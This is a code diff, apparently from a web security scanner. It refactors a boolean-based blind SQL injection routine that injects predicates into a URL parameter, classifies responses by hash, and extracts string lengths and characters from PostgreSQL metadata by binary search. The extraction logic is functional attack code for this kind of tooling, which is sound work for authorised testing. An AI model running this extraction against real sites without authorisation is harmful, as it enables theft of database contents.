@@ -2016,6 +2016,7 @@ def _generic_boolean_scalar_extractor(
         report(
             candidate, used, observed,
             "TRUE_CLASS" if control_digest == true_hash else "UNKNOWN_CLASS",
+            phase="oracle_revalidation",
         )
     if (
         control_hashes[0] != true_hash or control_hashes[1] != true_hash
@@ -2024,31 +2025,35 @@ def _generic_boolean_scalar_extractor(
         raise ValueError("Boolean oracle response classes were not repeatable.")
     false_hash = control_hashes[2]
 
-    def predicate_twice(predicate: str) -> bool:
+    def predicate_once(predicate: str, phase: str) -> bool:
         nonlocal used
-        outcomes = []
-        for _ in range(2):
-            if used >= request_budget:
-                raise ValueError("Boolean metadata request budget exhausted.")
-            candidate = selected + build_predicate_suffix(predicate) + "-- "
-            observed = request(_make_url(url, parameter, candidate))
-            used += 1
-            if observed.status_code != baseline.status_code or _body_has_sql_error(
-                observed.body.decode("utf-8", errors="replace")
-            ):
-                report(candidate, used, observed, "UNKNOWN_CLASS")
-                raise ValueError("Boolean scalar predicate was rejected by the DBMS.")
-            digest = _digest(observed, selected, candidate)
-            oracle_class = (
-                "TRUE_CLASS" if digest == true_hash
-                else "FALSE_CLASS" if digest == false_hash
-                else "UNKNOWN_CLASS"
-            )
-            report(candidate, used, observed, oracle_class)
-            outcomes.append(True if oracle_class == "TRUE_CLASS" else False if oracle_class == "FALSE_CLASS" else None)
-        if outcomes[0] is None or outcomes[0] != outcomes[1]:
+        if used >= request_budget:
+            raise ValueError("Boolean metadata request budget exhausted.")
+        candidate = selected + build_predicate_suffix(predicate) + "-- "
+        observed = request(_make_url(url, parameter, candidate))
+        used += 1
+        if observed.status_code != baseline.status_code or _body_has_sql_error(
+            observed.body.decode("utf-8", errors="replace")
+        ):
+            report(candidate, used, observed, "UNKNOWN_CLASS", phase=phase)
+            raise ValueError("Boolean scalar predicate was rejected by the DBMS.")
+        digest = _digest(observed, selected, candidate)
+        oracle_class = (
+            "TRUE_CLASS" if digest == true_hash
+            else "FALSE_CLASS" if digest == false_hash
+            else "UNKNOWN_CLASS"
+        )
+        report(candidate, used, observed, oracle_class, phase=phase)
+        if oracle_class == "UNKNOWN_CLASS":
+            raise ValueError("Boolean scalar predicate returned an unknown response class.")
+        return oracle_class == "TRUE_CLASS"
+
+    def predicate_twice(predicate: str) -> bool:
+        first = predicate_once(predicate, "result_verification")
+        second = predicate_once(predicate, "result_verification")
+        if first != second:
             raise ValueError("Boolean scalar predicate was not repeatable.")
-        return bool(outcomes[0])
+        return first
 
     def extract(expression: str, max_length: int, length_function: str, substring_function: str) -> str:
         if length_function not in {"LENGTH", "LEN"} or substring_function not in {"SUBSTRING", "SUBSTR"}:
@@ -2057,11 +2062,13 @@ def _generic_boolean_scalar_extractor(
         low, high = 0, max_length
         while low < high:
             middle = (low + high) // 2
-            if predicate_twice(f"{length_expr}>{middle}"):
+            if predicate_once(f"{length_expr}>{middle}", "scalar_extraction"):
                 low = middle + 1
             else:
                 high = middle
-        if low == max_length and predicate_twice(f"{length_expr}>{max_length}"):
+        if low == max_length and predicate_once(
+            f"{length_expr}>{max_length}", "scalar_extraction"
+        ):
             raise ValueError("Boolean metadata scalar exceeded its length bound.")
         output = []
         for position in range(1, low + 1):
@@ -2069,26 +2076,15 @@ def _generic_boolean_scalar_extractor(
             lo, hi = 32, 126
             while lo < hi:
                 middle = (lo + hi) // 2
-                if predicate_twice(f"{char_expr}>{middle}"):
+                if predicate_once(f"{char_expr}>{middle}", "scalar_extraction"):
                     lo = middle + 1
                 else:
                     hi = middle
-            # One repeatable range predicate replaces two separate boundary
-            # checks without weakening the printable-ASCII validation. The
-            # original form repeats char_expr twice, which can push a dump cell
-            # expression over bounded request-input limits; use the equivalent
-            # single-reference NOT BETWEEN form when that would happen.
-            legacy_range = f"({char_expr}<32 OR {char_expr}>126)"
-            compact_range = f"({char_expr} NOT BETWEEN 32 AND 126)"
-            try:
-                legacy_candidate = (
-                    selected + build_predicate_suffix(legacy_range) + "-- "
-                )
-                use_legacy_range = len(legacy_candidate.encode("utf-8")) <= 512
-            except ValueError:
-                use_legacy_range = False
-            range_predicate = legacy_range if use_legacy_range else compact_range
-            if predicate_twice(range_predicate):
+            # The final exact-scalar verification below repeats the recovered
+            # value predicate. Per-bit binary-search predicates need one request:
+            # a transient classification error is caught by that final check.
+            range_predicate = f"({char_expr} NOT BETWEEN 32 AND 126)"
+            if predicate_once(range_predicate, "scalar_extraction"):
                 raise ValueError("Boolean metadata contained unsupported non-printable characters.")
             output.append(chr(lo))
         return "".join(output)
@@ -2224,12 +2220,12 @@ def enumerate_postgresql_metadata(
         return request(candidate_url)
 
     def report(value: str, repetition: int, observation: ScannerObservation,
-               oracle_class: str = "UNKNOWN_CLASS") -> None:
+               oracle_class: str = "UNKNOWN_CLASS", *, phase: str = "probe") -> None:
         if probe_callback is None:
             return
         outcome, failure_reason, _has_error = _probe_characteristics(observation, value)
         probe_callback({
-            "phase": "probe", "technique": "enumeration",
+            "phase": phase, "technique": "enumeration",
             "repetition": repetition, "status": observation.status_code,
             "duration_ms": observation.duration_ms,
             "response_bytes": observation.response_bytes,
